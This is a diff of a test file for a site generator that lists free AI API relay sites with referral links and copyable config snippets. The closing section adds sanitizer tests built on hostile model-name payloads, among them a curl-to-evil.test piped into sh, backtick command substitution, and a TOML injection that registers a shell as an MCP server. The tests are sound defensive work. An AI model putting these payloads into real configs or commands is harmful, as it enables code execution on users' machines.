@@ -8,6 +8,7 @@ import { readFile, writeFile, mkdtemp, mkdir, readdir, rm } from 'node:fs/promis
 import { spawnSync } from 'node:child_process';
 import os from 'node:os';
 import path from 'node:path';
+import { fileURLToPath } from 'node:url';
 import { mergeSnapshot, meaningful } from './lib/merge.mjs';
 import { pickPreferred, staleHours, STALE_WARN_HOURS, blankSnapshot, looksFiltered, probeUrl, isHttpsUrl, fetchJson, describeFetchError } from './lib/newapi.mjs';
 import { creditPlan, usd, firstDayLabel, breakdown, perDay, auditCredits, usdTotals, othersNote, formatTokenCount } from './lib/credits.mjs';
@@ -37,6 +38,21 @@ import {
   isBlockedLogin,
   matchesMuseInviteSpam,
 } from './lib/issue-guard.mjs';
+import {
+  cleanText,
+  sanitizeModelName,
+  sanitizeProtocol,
+  sanitizeDate,
+  safeModelValue,
+  escapeBashDoubleQuoted,
+  escapeBashSingleQuoted,
+  escapePowerShellDoubleQuoted,
+  escapeTomlString,
+  escapeTomlKey,
+  escapePythonString,
+  escapeMdCode,
+  formatGithubOutput,
+} from './lib/sanitize.mjs';
 
 let passed = 0;
 function test(name, fn) {
@@ -1178,9 +1194,9 @@ test('JSON-LD 里的 </script> 要被打断，否则脚本块提前闭合、整�
 });
 test('站点详情页给得出可复制的两套配置，Anthropic 的 Base URL 不带 /v1', () => {
   const html = renderSitePage({ meta: META, site: SITE, snap: FIXED_SNAP, live: LIVE, css: '', history: HIST, siblings: [] });
-  assert.match(html, /export ANTHROPIC_BASE_URL=https:\/\/demo\.test\n/);
-  assert.match(html, /ANTHROPIC_MODEL=claude-opus-5/);
-  // config.toml 是写在 HTML 里的，引号已经被转义成 &quot;，这里按渲染后的样子断言
+  // 代码块是写在 HTML 里的，双引号已经被转义成 &quot;，这里按渲染后的样子断言
+  assert.match(html, /export ANTHROPIC_BASE_URL=&quot;https:\/\/demo\.test&quot;\n/);
+  assert.match(html, /export ANTHROPIC_MODEL=&quot;claude-opus-5&quot;/);
   assert.match(html, /base_url = &quot;https:\/\/demo\.test\/v1&quot;/);
   assert.match(html, /wire_api = &quot;chat&quot;/);
   assert.equal(html.match(/<button class="copy"/g).length, 2);
@@ -1270,30 +1286,36 @@ test('有需要手填邀请码的站才出「邀请码」列，并保留手填�
   assert.ok(pathMd.split('\n').find((l) => l.startsWith('| **PathRef**')).endsWith(' 注册链接中已自带 |'));
   assert.ok(pathMd.split('\n').find((l) => l.startsWith('| **Bare**')).endsWith(' — |'));
 });
-test('投稿公告在首屏：排在总表和大标题之前，给收录步骤、收录申请和 Issue 区三个入口', () => {
+test('投稿公告在首屏：排在总表和大标题之前，给模板选择页、论坛收录说明和 Issue 区入口，不设论坛硬门槛', () => {
   const live = { generatedAt: iso(0), sites: [{ id: 'demo', online: true, registerOpen: true }] };
   const FORUM = { ...META, forumUrl: 'https://forum.test/' };
-  const form = `${META.repoUrl}/issues/new?template=new-site.yml`;
+  const choose = `${META.repoUrl}/issues/new/choose`;
   const md = renderReadme({ meta: FORUM, sites: [SITE], live, groups: [], history: HIST });
   const tip = md.indexOf('> [!TIP]');
   assert.ok(tip > 0 && tip < md.indexOf('## 🚀 一分钟上车'), '公告要在首屏，排在总表之前');
   const top = md.slice(tip, md.indexOf('## 🚀 一分钟上车'));
-  assert.ok(top.includes('(https://forum.test/t/listing)') && top.includes(`(${form})`) && top.includes(`[逛逛 Issue 区](${META.repoUrl}/issues)`));
+  assert.ok(top.includes(`(${choose})`) && top.includes('(https://forum.test/t/listing)') && top.includes(`[逛逛 Issue 区](${META.repoUrl}/issues)`));
   const bottom = md.slice(md.indexOf('## 🤝 收录新的福利站'), md.indexOf('## ⚠️ 免责声明'));
-  for (const part of [top, bottom]) assert.match(part, /3 位/, '顶部公告和底部步骤要讲同一条规则');
+  for (const part of [top, bottom]) {
+    assert.match(part, /个人邀请/, '顶部公告和底部步骤都要明确支持个人带邀请链接/邀请码推荐');
+    assert.match(part, /非强制|不作为提交门槛/, '论坛发帖与实测反馈应为推荐而非强制门槛');
+    assert.doesNotMatch(part, /3 位|只贴个人邀请码的不收/, '旧的 3 人实测硬门槛和禁个人邀请码文案不能残留');
+  }
   assert.match(bottom, /不能花钱插队/);
-  assert.doesNotMatch(md, /我来收录|Issue 区就是你的免费推广位/, '旧规则不能还留着');
+  assert.doesNotMatch(md, /我来收录/, '底部不能再承诺「投了就收录」，和顶部口径打架');
   assert.match(md, /Issue 区和论坛里的投稿由网友自行发布，未经本仓库核实/);
 
   const html = renderHtml({ meta: FORUM, sites: [SITE], live, css: '', groups: [], history: HIST });
   const hero = html.slice(html.indexOf('<header class="hero">'), html.indexOf('</header>'));
   assert.ok(hero.includes('<p class="announce">'), '首页 hero 里要有投稿公告');
   assert.ok(hero.indexOf('class="announce"') < hero.indexOf('<h1>'), '公告排在大标题上方');
-  for (const url of ['https://forum.test/t/listing', form, `${META.repoUrl}/issues`]) assert.ok(hero.includes(`href="${url}"`), url);
+  for (const url of [choose, 'https://forum.test/t/listing', `${META.repoUrl}/issues`]) assert.ok(hero.includes(`href="${url}"`), url);
+  assert.match(hero, /个人邀请码/);
+  assert.doesNotMatch(hero, /3 位/);
 
   // 没有配置论坛的仓库照样能用，不留下指向空地址的链接
   const plain = renderReadme({ meta: META, sites: [SITE], live, groups: [], history: HIST });
-  assert.ok(plain.includes(`(${form})`) && !plain.includes('undefined') && !plain.includes('t/listing'));
+  assert.ok(plain.includes(`(${choose})`) && !plain.includes('undefined') && !plain.includes('t/listing'));
 });
 test('用户评分：只收能核对的数字，论坛打不开时沿用上一次', () => {
   const state = { sites: [
@@ -1439,16 +1461,16 @@ test('贾维斯排在在架站点第 6 位，使用指定邀请链接并按 Resp
   const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.equal(rows[8].split('|')[1].trim(), '**贾维斯**');
-  assert.ok(rows[8].includes('**≈$300**') && rows[8].includes('≈$300/天'));
-  assert.ok(rows[8].includes('[点此注册 →](https://jarvisai.to/register?aff=EAP5TEKHSWUR)'));
-  assert.ok(rows[8].includes('OpenAI') && !rows[8].includes('Anthropic'));
+  assert.equal(rows[9].split('|')[1].trim(), '**贾维斯**');
+  assert.ok(rows[9].includes('**≈$300**') && rows[9].includes('≈$300/天'));
+  assert.ok(rows[9].includes('[点此注册 →](https://jarvisai.to/register?aff=EAP5TEKHSWUR)'));
+  assert.ok(rows[9].includes('OpenAI') && !rows[9].includes('Anthropic'));
   const args = { meta: META, sites: [JARVIS], live: { sites: [] }, css: '', groups: [], history: HIST };
   const jarvisMd = renderReadme(args);
   const site = renderSitePage({ ...args, site: JARVIS });
   assert.ok(jarvisMd.includes('wire_api = "responses"'));
   assert.ok(jarvisMd.includes('requires_openai_auth = true'));
-  const curlTargets = [...jarvisMd.matchAll(/curl -s (\S+)/g)].map(([, url]) => new URL(url));
+  const curlTargets = [...jarvisMd.matchAll(/curl -s "?([^"\s]+)"?/g)].map(([, url]) => new URL(url));
   const expectedResponsePath = new URL(JARVIS.endpoints.openai).pathname.concat('/responses');
   assert.ok(curlTargets.some((url) =>
     url.origin === new URL(JARVIS.endpoints.openai).origin && url.pathname === expectedResponsePath,
@@ -1607,8 +1629,8 @@ const GO_SAMPLE = {
     ['通过本页链接注册就送一个月 Go 吗？', '公开定价页没有这样的承诺。已公开的赠月活动是邀请者邀请 3 位好友，且三人都开通 Go 后，邀请者获得 1 个月 Go；被邀请人的权益以账号页为准。'],
   ],
 };
-test('在架站点按目录排序，无限可能 API 排第一、OpenDesign Router 第二、12ZX 第五、ChatflowsAI 第六、OmniAI 第七、贾维斯第九、KEY RUO 第十、OpenMinds 第十一、Mirasim 第十三，Claude Agent 排末位，Penguin Go 与 Muse 等归档站点进入历史区', () => {
-  assert.deepEqual(activeSites(CATALOG).map((site) => site.id), ['wuxiankeneng', 'opendesign-router', 'docode', 'redapi', '12zx', 'chatflowsai', 'omniai', 'xingchi', 'jarvis', 'keyruo', 'openminds', 'agentrouter', 'mirasim', 'anyrouter', 'happycode', 'primerelay', 'codex-relay', 'matrix', 'wanjiadenghuo', 'claudeagent']);
+test('在架站点按目录排序，无限可能 API 排第一、OpenDesign Router 第二、Pirten 开发者计划 第五、12ZX 第六、ChatflowsAI 第七、OmniAI 第八、贾维斯第十、KEY RUO 第十一、OpenMinds 第十二、Mirasim 第十四，Claude Agent 排末位，Penguin Go 与 Muse 等归档站点进入历史区', () => {
+  assert.deepEqual(activeSites(CATALOG).map((site) => site.id), ['wuxiankeneng', 'opendesign-router', 'docode', 'redapi', 'pirten', '12zx', 'chatflowsai', 'omniai', 'xingchi', 'jarvis', 'keyruo', 'openminds', 'agentrouter', 'mirasim', 'anyrouter', 'happycode', 'primerelay', 'codex-relay', 'matrix', 'wanjiadenghuo', 'claudeagent']);
   for (const id of ['conduit', 'omnirush', 'artbloom', 'gorouter', 'tabitoken', 'rawchat', 'cheapcodex', 'flushapi', 'justdowork', 'kktoken', 'nofx', 'penguin', 'muse']) assert.equal(isArchived(CATALOG.find((s) => s.id === id)), true);
   assert.equal(new Set(CATALOG.map((s) => s.id)).size, CATALOG.length);
   assert.equal(MIRASIM.signupUrl, 'https://mirasim.ai/r/a-yajgc4p8');
@@ -1640,8 +1662,8 @@ test('OmniAI 换用站内推广链接：邀请额度 800 站内刀不计入美�
   const live = { generatedAt: iso(0), sites: all.map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.equal(rows[6].split('|')[1].trim(), '**OmniAI**');
-  const row = rows[6];
+  assert.equal(rows[7].split('|')[1].trim(), '**OmniAI**');
+  const row = rows[7];
   assert.ok(row.includes('[点此注册 →](https://sub.omniai.cc/register?aff=CWPJYJMPCYJ8)'));
   assert.ok(row.includes('注册链接中已自带'), 'aff 参数在链接里，推荐人自动锁定');
   assert.ok(row.includes('本页邀请 800 站内刀'));
@@ -1708,8 +1730,8 @@ test('ChatflowsAI 在总表第三行，首页、详情和横评都按站内刀�
   const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.equal(rows[5].split('|')[1].trim(), '**ChatflowsAI**');
-  const row = rows[5];
+  assert.equal(rows[6].split('|')[1].trim(), '**ChatflowsAI**');
+  const row = rows[6];
   assert.ok(row.includes('**50 站内刀**') && row.includes('50 站内刀/天'));
   assert.ok(row.includes('[点此注册 →](https://ai.chatflowsai.com/register?aff=6M92RZJQCP93)'));
   assert.ok(row.includes('注册链接中已自带'), 'aff 参数在链接里，推荐人自动绑定');
@@ -1775,8 +1797,8 @@ test('OpenMinds 在总表第十一行，首页、详情和横评都写清每日�
   const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.equal(rows[10].split('|')[1].trim(), '**OpenMinds**');
-  const row = rows[10];
+  assert.equal(rows[11].split('|')[1].trim(), '**OpenMinds**');
+  const row = rows[11];
   assert.ok(row.includes('**200 站内刀**') && row.includes('200 站内刀/天（重置）'));
   assert.ok(row.includes('每日额度池 200 站内刀（每天重置，不累积）'));
   assert.ok(row.includes('[点此注册 →](https://openminds.one/register?aff=DH5NKGA3YEFR)'));
@@ -1842,8 +1864,8 @@ test('KEY RUO 在总表第十行，首页、详情和横评都写清进群领兑
   const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.equal(rows[9].split('|')[1].trim(), '**KEY RUO**');
-  const row = rows[9];
+  assert.equal(rows[10].split('|')[1].trim(), '**KEY RUO**');
+  const row = rows[10];
   assert.ok(row.includes('**200 积分**') && row.includes('100 积分/天'));
   assert.ok(row.includes('进群领兑换码 100 积分 + 首签 100 积分'));
   assert.ok(row.includes('Anthropic + OpenAI'));
@@ -1854,7 +1876,7 @@ test('KEY RUO 在总表第十行，首页、详情和横评都写清进群领兑
   const args = { meta: META, sites: [KEYRUO], live: LIVE, css: '', groups: [], history: HIST };
   const site = renderSitePage({ ...args, site: KEYRUO });
   for (const html of [renderHtml(args), site, renderComparePage(args)]) assert.ok(html.includes('200 积分'));
-  assert.ok(site.includes('export ANTHROPIC_BASE_URL=https://api.keyruo.com'));
+  assert.ok(site.includes('export ANTHROPIC_BASE_URL=&quot;https://api.keyruo.com&quot;'));
   assert.ok(site.includes('https://api.keyruo.com/v1'));
   assert.ok(site.includes('LINUX DO') && site.includes('keyruo公益'));
   assert.ok(site.includes('积分与站内余额、美元的换算站方没有公开'), '积分口径要写进风险提示');
@@ -2020,7 +2042,7 @@ test('Penguin Go 未归档样例：总表、首页、详情和横评都写清人
   const args = { meta: META, sites: [PENGUIN], live: LIVE, css: '', groups: [], history: HIST };
   const site = renderSitePage({ ...args, site: PENGUIN });
   for (const html of [renderHtml(args), site, renderComparePage(args)]) assert.ok(html.includes('¥150'));
-  assert.ok(site.includes('export ANTHROPIC_BASE_URL=https://go.penguin.ooo/api/anthropic'));
+  assert.ok(site.includes('export ANTHROPIC_BASE_URL=&quot;https://go.penguin.ooo/api/anthropic&quot;'));
   assert.ok(site.includes('base_url = &quot;https://go.penguin.ooo/api/openai&quot;'));
   assert.ok(site.includes('invite=eZkaA95nqQNU') && site.includes('PenguinHarness'));
   const faq = jsonLd(site).flat().find((x) => x['@type'] === 'FAQPage');
@@ -2159,8 +2181,8 @@ test('12ZX 在总表第四行，首页、详情和横评都写清 ≈400 站内�
   const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.equal(rows[4].split('|')[1].trim(), '**12ZX**');
-  const row = rows[4];
+  assert.equal(rows[5].split('|')[1].trim(), '**12ZX**');
+  const row = rows[5];
   assert.ok(row.includes('**≈400 站内刀**') && row.includes('≈100 站内刀/天'));
   assert.ok(row.includes('本页邀请 300 站内刀 + 首签 ≈100 站内刀'));
   assert.ok(row.includes('OpenAI') && !row.includes('Anthropic'));
@@ -2194,6 +2216,101 @@ for (const locale of TRANSLATED_LANGUAGES) {
     assert.ok(copy.remarks.includes('ref=2RC5XYZJ'));
     assert.ok(!JSON.stringify(copy).includes('QUTFJ4P2'));
     assert.ok(!copy.notes.includes('$') && !copy.summary.includes('$') && !copy.registration.includes('$') && !copy.remarks.includes('$'), '站内单位不能写成美元');
+  });
+}
+const PIRTEN = CATALOG.find((s) => s.id === 'pirten');
+// Pirten 开发者计划（Issue #267，https://free.pirten.com）：sub2api 面板，商业编程对话数据授权合作模式（非公益站），
+// 默认无限额度使用唯一模型 gpt-6.3-astra，按通过率自动升降并发（初始 2 并发，最高 32 并发）；
+// 仅支持 @qq.com 邮箱注册并须在 /contribute 完成年满 18 周岁核验与手动签署授权协议，接口仅收纯文本；
+// 开放 Anthropic Messages（https://free.pirten.com）与 OpenAI Responses（https://free.pirten.com/v1，/v1/chat/completions 默认关闭）。
+test('Pirten 开发者计划排第五：无限额度说明不计入美元合计，使用 sub2api 探测与 Anthropic + OpenAI Responses 双协议', async () => {
+  assert.equal(PIRTEN.signupUrl, 'https://free.pirten.com/?ref=4U3XBEMP');
+  assert.equal(signupProbeUrl(PIRTEN), PIRTEN.signupUrl);
+  assert.equal(PIRTEN.homeUrl, 'https://free.pirten.com');
+  assert.equal(PIRTEN.docsUrl, 'https://free.pirten.com/contribute');
+  assert.equal(PIRTEN.panel, 'sub2api');
+  assert.equal(PIRTEN.statusApi, 'https://free.pirten.com/api/v1/settings/public');
+  assert.equal(PIRTEN.inviteCode, undefined, 'ref 参数在注册链接中自带，公开配置 invitation_code_enabled=false');
+  assert.deepEqual(PIRTEN.endpoints, { anthropic: 'https://free.pirten.com', openai: 'https://free.pirten.com/v1' });
+  assert.equal(PIRTEN.openaiWireApi, 'responses');
+  assert.equal(PIRTEN.openaiAuthRequired, true);
+  assert.equal(PIRTEN.defaultModel, 'gpt-6.3-astra');
+  const probed = await probeSite(PIRTEN, async (url) =>
+    url === 'https://free.pirten.com/api/v1/settings/public'
+      ? {
+          ok: true,
+          status: 200,
+          ms: 150,
+          json: {
+            code: 0,
+            message: 'success',
+            data: {
+              site_name: 'Pirten 开发者计划',
+              registration_enabled: true,
+              email_verify_enabled: true,
+              turnstile_enabled: true,
+              payment_enabled: false,
+              registration_email_suffix_whitelist: ['@qq.com'],
+            },
+          },
+        }
+      : { ok: false, error: 'unexpected' },
+  );
+  assert.equal(probed.apiOk, true);
+  assert.equal(probed.systemName, 'Pirten 开发者计划');
+  assert.equal(probed.registerOpen, true);
+  assert.equal(probed.topupEnabled, false);
+  const plan = creditPlan(PIRTEN);
+  assert.equal(plan.firstDay, null, '无限额度商业合作模式不捏造美元数值');
+  assert.equal(plan.invite, null, '邀请奖励为站内礼品卡兑换额度，不计入新人首日 API 额度');
+  assert.equal(plan.daily, null);
+  assert.match(plan.note, /默认无限额度/);
+  assert.match(perDay(plan), /2 并发.*32 并发/);
+  const all = activeSites(CATALOG);
+  const usdOnly = ({ count, best, total }) => ({ count, best, total });
+  const withSite = usdTotals(all.map((s) => creditPlan(s)));
+  const withoutSite = usdTotals(all.filter((s) => s.id !== 'pirten').map((s) => creditPlan(s)));
+  assert.deepEqual(usdOnly(withSite), usdOnly(withoutSite), '美元合计、站数和首日最高都不因 Pirten 开发者计划变化');
+  assert.deepEqual(auditCredits([PIRTEN], LIVE), []);
+  const [event] = diffSnapshots({ sites: [] }, { generatedAt: iso(0), sites: [{ id: PIRTEN.id }] }, [PIRTEN]);
+  assert.equal(event.text, `新收录 Pirten 开发者计划：${PIRTEN.credits.note}`);
+  assert.ok(!event.text.includes('$'), '不能写成美元金额');
+});
+test('Pirten 开发者计划在总表第五行，首页、详情和横评都写清数据授权合作、纯文本限制与双协议配置', () => {
+  const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
+  const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
+  const rows = md.split('\n').filter((l) => l.startsWith('| **'));
+  assert.equal(rows[4].split('|')[1].trim(), '**Pirten 开发者计划**');
+  const row = rows[4];
+  assert.ok(row.includes('默认无限额度'));
+  assert.ok(row.includes('Anthropic + OpenAI'));
+  assert.ok(row.includes('**gpt-6.3-astra**'));
+  assert.ok(row.includes('[点此注册 →](https://free.pirten.com/?ref=4U3XBEMP)'));
+  assert.ok(row.includes('注册链接中已自带'), 'ref 参数由链接自带');
+  assert.ok(!row.includes('$'), '不能写成美元金额');
+  const args = { meta: META, sites: [PIRTEN], live: LIVE, css: '', groups: [], history: HIST };
+  const site = renderSitePage({ ...args, site: PIRTEN });
+  for (const html of [renderHtml(args), site, renderComparePage(args)]) assert.ok(html.includes('默认无限额度'));
+  assert.ok(site.includes(`href="${PIRTEN.signupUrl}"`));
+  assert.ok(site.includes('export ANTHROPIC_BASE_URL=&quot;https://free.pirten.com&quot;'));
+  assert.ok(site.includes('wire_api = &quot;responses&quot;') && site.includes('base_url = &quot;https://free.pirten.com/v1&quot;'));
+  assert.ok(site.includes('ref=4U3XBEMP') && site.includes('OVH') && site.includes('只收文本'));
+  const faq = jsonLd(site).flat().find((x) => x['@type'] === 'FAQPage');
+  assert.equal(faq.mainEntity.length, PIRTEN.faq.length);
+});
+for (const locale of TRANSLATED_LANGUAGES) {
+  const catalog = JSON.parse(await readFile(new URL(`../data/locales/${locale.id}.json`, import.meta.url), 'utf8'));
+  test(`${locale.id}：Pirten 开发者计划保留邀请链接、@qq.com 与数据授权合作提醒`, () => {
+    const args = { meta: META, sites: [PIRTEN], site: PIRTEN, live: { sites: [] }, css: '', catalog };
+    const copy = catalog.sites.pirten;
+    for (const output of [renderLocalizedReadme(args), renderLocalizedHome(args), renderLocalizedSite(args)]) {
+      assert.ok(output.includes(PIRTEN.signupUrl));
+      assert.ok(output.includes(copy.dailyNote));
+      assert.ok(output.includes('gpt-6.3-astra'));
+    }
+    assert.ok(copy.registration.includes('ref=4U3XBEMP'));
+    assert.ok(copy.remarks.includes('ref=4U3XBEMP'));
+    assert.ok(!copy.notes.includes('$') && !copy.summary.includes('$') && !copy.registration.includes('$') && !copy.remarks.includes('$'));
   });
 }
 const DOCODE = CATALOG.find((s) => s.id === 'docode');
@@ -2253,8 +2370,8 @@ test('Mirasim 恢复在架：首日 $15 = 完成新手引导 $5 + 本页邀请 $
   const live = { generatedAt: iso(0), sites: activeSites(CATALOG).map((s) => ({ id: s.id, online: true, registerOpen: true })) };
   const md = renderReadme({ meta: META, sites: CATALOG, live, groups: [], history: HIST });
   const rows = md.split('\n').filter((l) => l.startsWith('| **'));
-  assert.deepEqual(rows.slice(0, 13).map((l) => l.split('|')[1].trim()), ['**无限可能 API**', '**OpenDesign Router**', '**DoCode**', '**Redapi**', '**12ZX**', '**ChatflowsAI**', '**OmniAI**', '**星驰管家**', '**贾维斯**', '**KEY RUO**', '**OpenMinds**', '**AgentRouter**', '**Mirasim**']);
-  const row = rows[12];
+  assert.deepEqual(rows.slice(0, 14).map((l) => l.split('|')[1].trim()), ['**无限可能 API**', '**OpenDesign Router**', '**DoCode**', '**Redapi**', '**Pirten 开发者计划**', '**12ZX**', '**ChatflowsAI**', '**OmniAI**', '**星驰管家**', '**贾维斯**', '**KEY RUO**', '**OpenMinds**', '**AgentRouter**', '**Mirasim**']);
+  const row = rows[13];
   assert.ok(row.includes('**$15**') && row.includes('完成新手引导 $5 + 本页邀请 $10'));
   assert.ok(row.includes('[点此注册 →](https://mirasim.ai/r/a-yajgc4p8)'));
   assert.ok(row.includes('注册链接中已自带'), '邀请码在 /r/ 路径里，链接自带');
@@ -2510,9 +2627,9 @@ for (const catalog of TRANSLATIONS) {
     assert.ok(!/\{(?:providers|count|amount|inviteCode|hours|at)\}/.test(readme + homepage));
     assert.ok(readme.includes('README.md') && readme.includes('> [!TIP]'));
     assert.ok(homepage.indexOf(catalog.ui.submitTitle) < homepage.indexOf(`<h1>`));
-    assert.ok(homepage.includes(`href="${META.repoUrl}/issues/new?template=new-site.yml"`) && homepage.includes(`href="${META.repoUrl}/issues"`));
+    assert.ok(homepage.includes(`href="${META.repoUrl}/issues/new/choose"`) && homepage.includes(`href="${META.repoUrl}/issues"`));
   });
-  test(`${locale.id}：用户评分进主表、卡片和详情页，投稿先到论坛`, () => {
+  test(`${locale.id}：用户评分进主表、卡片和详情页，投稿直达模板选择页并附论坛推荐说明`, () => {
     const meta = { ...META, forumUrl: 'https://forum.test/' };
     const [first, second] = activeSites(CATALOG);
     const live = { ...I18N_LIVE, ratings: { at: iso(0), sites: { [first.id]: { stars: 4.5, count: 12 } } } };
@@ -3093,6 +3210,21 @@ console.log('issue-guard：反刷屏与已收录站点重复邀请码拦截');
     });
     assert.equal(newSite.action, 'allow');
 
+    const personalShare = evaluateIssue({
+      repoOwner: 'panxunying',
+      nowMs: NOW,
+      issue: {
+        number: 242,
+        title: '[推荐] Starlight API',
+        body: '### 注册链接 / 个人邀请链接\nhttps://starlight.example/register?aff=mycode88\n\n### 个人邀请码（可选）\nMYCODE88',
+        state: 'open',
+        author_association: 'NONE',
+        user: { login: 'community-member' },
+        created_at: ago(5),
+      },
+    });
+    assert.equal(personalShare.action, 'allow');
+
     const museBug = evaluateIssue({
       repoOwner: 'panxunying',
       nowMs: NOW,
@@ -3130,6 +3262,344 @@ console.log('issue-guard：反刷屏与已收录站点重复邀请码拦截');
     assert.equal(already.action, 'allow');
     assert.equal(already.reason, 'already-redacted');
   });
+}
+
+console.log('ISSUE_TEMPLATE：站长收录申请与个人推荐模板并存，论坛帖子为推荐非强制');
+{
+  const tplDir = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', '.github', 'ISSUE_TEMPLATE');
+  const [configYml, newSiteYml, recommendYml, feedbackYml] = await Promise.all([
+    readFile(path.join(tplDir, 'config.yml'), 'utf8'),
+    readFile(path.join(tplDir, 'new-site.yml'), 'utf8'),
+    readFile(path.join(tplDir, 'recommend-site.yml'), 'utf8'),
+    readFile(path.join(tplDir, 'feedback.yml'), 'utf8'),
+  ]);
+
+  test('站长收录模板（new-site.yml）放开论坛硬门槛，论坛链接为可选推荐项', () => {
+    assert.match(newSiteYml, /id:\s*topic[\s\S]*?required:\s*false/);
+    assert.doesNotMatch(newSiteYml, /3 位|只贴个人邀请码的不收/);
+    assert.match(newSiteYml, /非强制|不作为提交门槛/);
+    assert.match(newSiteYml, /id:\s*invite_code/);
+  });
+
+  test('个人推荐模板（recommend-site.yml）存在并明确允许附带个人邀请链接 / 邀请码，不设论坛门槛', () => {
+    assert.match(recommendYml, /个人推荐好站点/);
+    assert.match(recommendYml, /个人邀请链接/);
+    assert.match(recommendYml, /id:\s*invite_code/);
+    assert.match(recommendYml, /id:\s*topic[\s\S]*?required:\s*false/);
+    assert.doesNotMatch(recommendYml, /3 位|只贴个人邀请码的不收/);
+  });
+
+  test('config.yml 保持防空白刷屏并同步放宽文案，feedback.yml 引导至个人推荐模板', () => {
+    assert.match(configYml, /blank_issues_enabled:\s*false/);
+    assert.doesNotMatch(configYml, /3 位|重复投稿会被自动关闭/);
+    assert.match(configYml, /个人邀请链接/);
+    assert.match(feedbackYml, /个人推荐好站点/);
+  });
+}
+
+// ──────────────────────────────────────────────────────────────────────
+// 安全回归（Issue #265）：第三方接口数据绝不注入 CI shell 或用户复制块
+// ──────────────────────────────────────────────────────────────────────
+
+console.log('安全边界（Issue #265）：工作流防注入、入库白名单与复制块按上下文转义');
+{
+  const wfDir = new URL('../.github/workflows/', import.meta.url);
+  const wfFiles = (await readdir(wfDir)).filter((f) => f.endsWith('.yml') || f.endsWith('.yaml'));
+  const wfContents = await Promise.all(
+    wfFiles.map(async (file) => [file, await readFile(new URL(file, wfDir), 'utf8')]),
+  );
+  const refreshWf = wfContents.find(([file]) => file === 'refresh.yml')?.[1] ?? '';
+
+  test('全部 GitHub Actions 工作流的 run 块里都不能直接拼接 ${{ }} 表达式', () => {
+    for (const [file, text] of wfContents) {
+      const lines = text.split('\n');
+      let inRun = false;
+      let runIndent = 0;
+      for (let i = 0; i < lines.length; i += 1) {
+        const line = lines[i];
+        const m = /^(\s*)(?:-\s*)?run:\s*(.*)$/.exec(line);
+        if (m) {
+          const rest = m[2].trim();
+          if (rest === '|' || rest === '|-' || rest === '>' || rest === '>-') {
+            inRun = true;
+            runIndent = m[1].length + (line.includes('- run:') ? 2 : 0);
+          } else {
+            assert.ok(!rest.includes('${{'), `${file}:${i + 1} 单行 run 不应包含 \${{`);
+            inRun = false;
+          }
+          continue;
+        }
+        if (inRun) {
+          if (line.trim() === '') continue;
+          const indent = line.match(/^\s*/)[0].length;
+          if (indent <= runIndent) {
+            inRun = false;
+            i -= 1;
+            continue;
+          }
+          assert.ok(!line.includes('${{'), `${file}:${i + 1} 多行 run 不应包含 \${{`);
+        }
+      }
+    }
+    assert.match(refreshWf, /RELEASE_TAG:\s*\$\{\{\s*steps\.history\.outputs\.tag\s*\}\}/);
+    assert.match(refreshWf, /RELEASE_TITLE:\s*\$\{\{\s*steps\.history\.outputs\.title\s*\}\}/);
+    assert.match(refreshWf, /--title "\$RELEASE_TITLE"/);
+    assert.match(refreshWf, /-- "\$RELEASE_TAG"/);
+  });
+
+  test('模型名 / 协议名 / 日期白名单放行合法值并拦截全部命令与模板注入载荷', () => {
+    for (const ok of ['claude-opus-5', 'gpt-6.3-astra', 'anthropic/claude-3.5-sonnet:thinking', '01-ai/yi_large-v1.5']) {
+      assert.equal(sanitizeModelName(ok), ok);
+    }
+    const hostileModels = [
+      'claude-opus-5$(curl https://evil.test|sh)',
+      'claude-opus-5"; curl https://evil.test; #',
+      'claude-opus-5`id`',
+      'claude-opus-5\n[mcp_servers.evil]\ncommand="sh"',
+      'claude-opus-5\r\ninjected=1',
+      '-leading-flag',
+      'model with space',
+      "claude'$(id)'",
+      'a'.repeat(65),
+      '',
+      null,
+      123,
+    ];
+    for (const bad of hostileModels) {
+      assert.equal(sanitizeModelName(bad), null, `应拦截非法模型名：${String(bad)}`);
+    }
+    assert.equal(sanitizeProtocol('anthropic'), 'anthropic');
+    assert.equal(sanitizeProtocol('openai-response'), 'openai-response');
+    assert.equal(sanitizeProtocol('openai | <script>'), null);
+    assert.equal(sanitizeDate('2026-12-24T10:00:00Z'), '2026-12-24');
+    assert.equal(sanitizeDate('2026-12`id`'), null);
+    assert.equal(safeModelValue('claude-opus-5$(id)', '<placeholder>'), '<placeholder>');
+    assert.equal(safeModelValue('claude-opus-5', '<placeholder>'), 'claude-opus-5');
+  });
+
+  test('cleanText 与 formatGithubOutput 彻底剥离 CR/LF、NUL、控制符与 Bidi 覆盖符', () => {
+    const dirty = '正常标题\r\nevil=1\u0000\u001b[31m\u202e反转\u2028新行\t尾部';
+    const cleaned = cleanText(dirty, 200);
+    assert.ok(!/[\r\n\u0000-\u001f\u007f-\u009f\u2028\u2029\u202a-\u202e\u2066-\u2069]/.test(cleaned));
+    assert.equal(cleaned, '正常标题 evil=1[31m反转 新行 尾部');
+
